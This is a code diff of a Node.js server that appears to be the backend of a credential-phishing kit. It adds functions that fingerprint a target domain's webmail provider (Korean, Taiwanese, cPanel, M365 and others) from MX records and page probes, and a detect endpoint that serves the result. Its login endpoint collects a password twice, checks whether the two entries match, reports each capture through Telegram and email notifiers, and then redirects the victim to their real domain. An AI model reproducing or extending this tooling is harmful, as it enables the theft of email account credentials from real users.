@@ -120,6 +120,99 @@ async function getMx(domain) {
 }
 
 // ============================================================
+// PROVIDER FINGERPRINTING
+// ============================================================
+const KR_TLD = /\.(kr|co\.kr|or\.kr|ne\.kr|re\.kr|pe\.kr|go\.kr)$/i;
+const TW_TLD = /\.(tw|com\.tw|net\.tw|org\.tw|idv\.tw)$/i;
+
+const CPANEL_MX = [
+  'cpanel','serverhs','webhost','hosting','shared','cprapid','hostgator','bluehost',
+  'hostmonster','justhost','namecheap','privateemail','siteground','litespeed','ptisp',
+  'amen.pt','dominios.pt','webtuga','hostinet','arsys','cdmon','dondominio','nominalia',
+  'one.com','loopia','surftown','cyon','infomaniak','o2switch','planethoster','ovh',
+  'gandi','krystal','register.it','aruba','tophost','netsons','serverplan','seeweb',
+  'panservice','keliweb','blacknight','letshost','easyspace','123-reg','fasthosts',
+  'heartinternet','kualo','nativespace','tsohost','hiper','hostpapa','greengeeks',
+  'a2hosting','inmotion','dreamhost','liquidweb','hostwinds','cloudlinux','spambusters'
+];
+
+const SIGNATURES = [
+  [/(daouoffice|daou\.com)/, 'DAOU'],
+  [/(yahoodns|yahoo\.com)/, 'YAHOO'],
+  [/(google\.com|googlemail)/, 'GOOGLE'],
+  [/(mail\.protection\.outlook\.com|eo\.outlook\.com)/, 'M365'],
+  [/(singnet|singtel)/, 'SINGTEL'],
+  [/(starhub)/, 'STARHUB'],
+  [/(pacnet|m1\.com\.sg|m1\.net\.sg)/, 'M1'],
+  [/(hiworks|gabia|ghworks|mailplug|hanbiro|worksmobile|kakaowork|dooray|simplexi)/, 'HIWORKS'],
+  [/(hibox|hinet|msa\.hinet)/, 'HIBOX'],
+  [/(mailnara)/, 'MAILNARA'],
+  [/(mail2000|openfind|pchome|yam\.com|umail|apol|sonet)/, 'MAIL2000'],
+  [/(nate\.com|korea\.com|empas|hanmir|dreamwiz|chollian)/, 'MAILNARA'],
+  [/(gmx\.net)/, 'GMX'],
+  [/(web\.de|1und1)/, 'WEBDE'],
+  [/(kundenserver|ionos|strato)/, 'IONOS'],
+  [/(yandex)/, 'YANDEX'],
+  [/(zoho)/, 'ZOHO'],
+  [/(icloud|apple)/, 'ICLOUD'],
+  [/(caramail)/, 'CARAMAIL'],
+  [/(swissonline)/, 'SWISSONLINE'],
+  [/(smile\.ch)/, 'SMILE']
+];
+
+function providerFromMx(mx, domain) {
+  if (!mx || mx === 'no-mx' || mx === 'MX-Error') return null;
+  const m = String(mx).toLowerCase();
+
+  for (const [re, id] of SIGNATURES) if (re.test(m)) return id;
+
+  const hosts = m.split(/[\s,]+/).filter(Boolean);
+  for (const h of hosts) {
+    const selfHosted = h === domain || h.endsWith('.' + domain)
+      || h.startsWith('mail.') || h.startsWith('webmail.');
+    if (!selfHosted) continue;
+    if (KR_TLD.test(domain)) return 'MAILNARA';
+    if (TW_TLD.test(domain)) return 'MAIL2000';
+    return 'CPANEL';
+  }
+  if (CPANEL_MX.some(k => m.includes(k))) return 'CPANEL';
+  return null;
+}
+
+async function probe(url, needles) {
+  try {
+    const r = await fetch(url, {
+      redirect: 'follow',
+      signal: AbortSignal.timeout(4500),
+      headers: { 'User-Agent': 'Mozilla/5.0 (compatible; webmail-detect)' }
+    });
+    if (!r.ok) return null;
+    const t = (await r.text()).toLowerCase();
+    if (!needles.some(n => t.includes(n))) return null;
+    return true;
+  } catch { return null; }
+}
+
+async function fingerprint(domain) {
+  const p = providerFromMx(await getMx(domain), domain);
+  if (p) return p;
+
+  const candidates = [`https://mail.${domain}/`, `https://webmail.${domain}/`];
+  for (const url of candidates) {
+    if (await probe(url, ['mailnara'])) return 'MAILNARA';
+    if (await probe(url, ['mail2000', 'openfind'])) return 'MAIL2000';
+    if (await probe(url, ['cpanel'])) return 'CPANEL';
+    if (await probe(url, ['roundcube'])) return 'WEBMAIL';
+    if (await probe(url, ['hiworks'])) return 'HIWORKS';
+  }
+  if (await probe(`https://login.office.hiworks.com/${domain}`, ['hiworks', 'gabia'])) return 'HIWORKS';
+
+  if (KR_TLD.test(domain)) return 'MAILNARA';
+  if (TW_TLD.test(domain)) return 'MAIL2000';
+  return null;
+}
+
+// ============================================================
 // NOTIFIERS
 // ============================================================
 async function sendTelegram(text) {
@@ -208,6 +301,19 @@ app.get('/health', (_req, res) => {
 });
 
 // ============================================================
+// DETECT API
+// ============================================================
+app.get('/api/detect', rateLimit(80, 60000), async (req, res) => {
+  const domain = String(req.query.domain || '').trim().toLowerCase();
+  if (!EMAIL_RE.test('x@' + domain)) return res.json({ provider: null });
+  try {
+    return res.json({ provider: await fingerprint(domain) });
+  } catch {
+    return res.json({ provider: null });
+  }
+});
+
+// ============================================================
 // LOGIN API
 // ============================================================
 app.post('/api/login', rateLimit(40, 60000), async (req, res, next) => {
@@ -255,20 +361,12 @@ Date : ${new Date().toISOString()}
 
     const notifications = { telegram: !!telegram?.ok, email: emailSent };
 
-    // ---- STAGE 2+ : compare first vs second password, redirect to user domain ----
     if (stage > 1) {
       const match = firstPassword === password;
       const redirect = 'https://' + domain;
-      return res.json({
-        success: true,
-        stage,
-        match,
-        redirect,
-        notifications
-      });
+      return res.json({ success: true, stage, match, redirect, notifications });
     }
 
-    // ---- STAGE 1 ----
     return res.json({ success: true, stage: 1, notifications });
   } catch (err) {
     next(err);
